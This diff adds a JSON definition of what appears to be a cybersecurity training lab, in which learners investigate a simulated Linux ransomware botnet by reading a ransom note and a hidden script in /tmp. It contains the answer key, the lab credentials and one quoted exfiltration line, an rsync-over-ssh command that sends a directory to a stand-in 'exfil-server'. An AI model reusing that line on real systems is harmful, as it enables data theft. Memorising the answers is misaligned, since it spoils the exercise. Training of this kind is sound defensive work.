@@ -1,0 +1,181 @@
+{
+  "title": "2026-12-01_Linux_P2P_Ransom_Botnet_Investigation_0f3",
+  "description": "Investigate a Linux P2P Ransom botnet attack that encrypted files and exfiltrated data from a victim machine.",
+  "prerequisites": [
+    "Basic knowledge of Unix/Linux",
+    "Basic networking knowledge"
+  ],
+  "outcomes": [
+    "Understanding ransomware behavior",
+    "Identifying C2 server communication",
+    "Analyzing malware artifacts"
+  ],
+  "state": "UNRELEASED",
+  "show_stepper_bar": true,
+  "levels": [
+    {
+      "title": "Introduction",
+      "level_type": "INFO_LEVEL",
+      "order": 0,
+      "estimated_duration": 0,
+      "minimal_possible_solve_time": null,
+      "content": "The victim machine was attacked by the Linux P2P Ransom botnet, a malware that combines ransomware capabilities with botnet functionality. The attackers encrypted some files and left a ransom note behind. Your task is to investigate the attack, understand the malware's behavior, and gather evidence for further analysis."
+    },
+    {
+      "title": "Get Access",
+      "level_type": "ACCESS_LEVEL",
+      "order": 1,
+      "estimated_duration": 0,
+      "minimal_possible_solve_time": null,
+      "passkey": "start",
+      "cloud_content": "To access the victim machine, use the following credentials:\n\nEntry Host: victim\nUsername: cyrano\nPassword: cyrano\n\nType the word 'start' to proceed to the next level.",
+      "local_content": "To access the victim machine, use the following credentials:\n\nEntry Host: victim\nUsername: cyrano\nPassword: cyrano\n\nType the word 'start' to proceed to the next level."
+    },
+    {
+      "title": "Identify the C2 Server Port",
+      "level_type": "TRAINING_LEVEL",
+      "order": 2,
+      "estimated_duration": 10,
+      "minimal_possible_solve_time": null,
+      "answer": "4443",
+      "answer_variable_name": null,
+      "content": "The attackers left a ransom note on the victim machine. Read this note and identify the C2 server port number used by the malware.",
+      "solution": "1. Access the victim machine:\n```bash\nssh cyrano@192.168.90.10\n```\nEnter the password `cyrano` when prompted.\n\n2. Navigate to the home directory:\n```bash\ncd /home/cyrano\n```\n\n3. Read the ransom note:\n```bash\ncat RANSOM_NOTE.txt\n```\n\n4. Identify the C2 server port number:\nThe ransom note contains instructions to connect to the C2 server. Look for the port number in the note. The relevant line is:\n```\n1. Connect to: c2-server:4443\n```\nThe C2 server port number is `4443`.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Hint 1",
+          "content": "The ransom note is located in the home directory of the victim machine. Use the `cat` command to read the file.",
+          "hint_penalty": 0,
+          "order": 0
+        },
+        {
+          "title": "Hint 2",
+          "content": "Look for the line in the ransom note that mentions connecting to the C2 server. The port number is part of this line.",
+          "hint_penalty": 1,
+          "order": 1
+        },
+        {
+          "title": "Hint 3",
+          "content": "The port number is a four-digit number following the colon (`:`) in the C2 server connection instruction.",
+          "hint_penalty": 2,
+          "order": 2
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "max_score": 10,
+      "variant_answers": false,
+      "reference_solution": [
+        {
+          "state_name": "read_ransom_note",
+          "prereq_state": [],
+          "cmd": "cat /home/cyrano/RANSOM_NOTE.txt",
+          "cmd_type": "bash-command",
+          "cmd_regex": "cat /home/cyrano/RANSOM_NOTE.txt",
+          "optional": false
+        }
+      ],
+      "expected_commands": [],
+      "commands_required": false
+    },
+    {
+      "title": "Identify the Ransomware Script",
+      "level_type": "TRAINING_LEVEL",
+      "order": 3,
+      "estimated_duration": 10,
+      "minimal_possible_solve_time": null,
+      "answer": "/tmp/.crypt_agent",
+      "answer_variable_name": null,
+      "content": "The attacker left a ransomware script describing different steps performed by the ransomware malware. Identify this script.",
+      "solution": "1. Access the victim machine:\n```bash\nssh cyrano@192.168.90.10\n```\nEnter the password `cyrano` when prompted.\n\n2. Navigate to the `/tmp` directory:\n```bash\ncd /tmp\n```\n\n3. List the files in the directory:\n```bash\nls -la\n```\n\n4. Identify the ransomware script:\nLook for a file named `.crypt_agent`. This is the ransomware script left behind by the attacker.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Hint 1",
+          "content": "The ransomware script is likely located in a common temporary directory. Use the `cd` command to navigate to `/tmp`.",
+          "hint_penalty": 0,
+          "order": 0
+        },
+        {
+          "title": "Hint 2",
+          "content": "Use the `ls -la` command to list all files in the directory, including hidden files.",
+          "hint_penalty": 1,
+          "order": 1
+        },
+        {
+          "title": "Hint 3",
+          "content": "The ransomware script is named `.crypt_agent`. Look for this file in the `/tmp` directory.",
+          "hint_penalty": 2,
+          "order": 2
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "max_score": 10,
+      "variant_answers": false,
+      "reference_solution": [
+        {
+          "state_name": "list_tmp_directory",
+          "prereq_state": [],
+          "cmd": "ls -la /tmp",
+          "cmd_type": "bash-command",
+          "cmd_regex": "ls -la /tmp",
+          "optional": false
+        }
+      ],
+      "expected_commands": [],
+      "commands_required": false
+    },
+    {
+      "title": "Identify the Exfiltration Destination",
+      "level_type": "TRAINING_LEVEL",
+      "order": 4,
+      "estimated_duration": 10,
+      "minimal_possible_solve_time": null,
+      "answer": "exfil-server:/var/exfil/victim/",
+      "answer_variable_name": null,
+      "content": "Analyze the ransomware script identified in the previous step to find the remote destination used to send files to the exfiltration server.",
+      "solution": "1. Access the victim machine:\n```bash\nssh cyrano@192.168.90.10\n```\nEnter the password `cyrano` when prompted.\n\n2. Navigate to the `/tmp` directory:\n```bash\ncd /tmp\n```\n\n3. Read the ransomware script:\n```bash\ncat .crypt_agent\n```\n\n4. Identify the remote destination:\nLook for the `_exfil` function in the script. The relevant line is:\n```bash\nrsync -az --timeout=10 -e \"ssh -o StrictHostKeyChecking=no\" \"${TARGET}/\" exfil-server:/var/exfil/victim/ 2>/dev/null || true\n```\nThe remote destination is `exfil-server:/var/exfil/victim/`.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Hint 1",
+          "content": "The remote destination is specified in the `_exfil` function of the ransomware script. Use the `cat` command to read the script.",
+          "hint_penalty": 0,
+          "order": 0
+        },
+        {
+          "title": "Hint 2",
+          "content": "Look for the `rsync` command in the `_exfil` function. The remote destination is the target path following the `rsync` command.",
+          "hint_penalty": 1,
+          "order": 1
+        },
+        {
+          "title": "Hint 3",
+          "content": "The remote destination is `exfil-server:/var/exfil/victim/`. This is the path where files are sent during exfiltration.",
+          "hint_penalty": 2,
+          "order": 2
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "max_score": 10,
+      "variant_answers": false,
+      "reference_solution": [
+        {
+          "state_name": "read_ransomware_script",
+          "prereq_state": [],
+          "cmd": "cat /tmp/.crypt_agent",
+          "cmd_type": "bash-command",
+          "cmd_regex": "cat /tmp/.crypt_agent",
+          "optional": false
+        }
+      ],
+      "expected_commands": [],
+      "commands_required": false
+    }
+  ],
+  "estimated_duration": 30,
+  "variant_sandboxes": false
+}
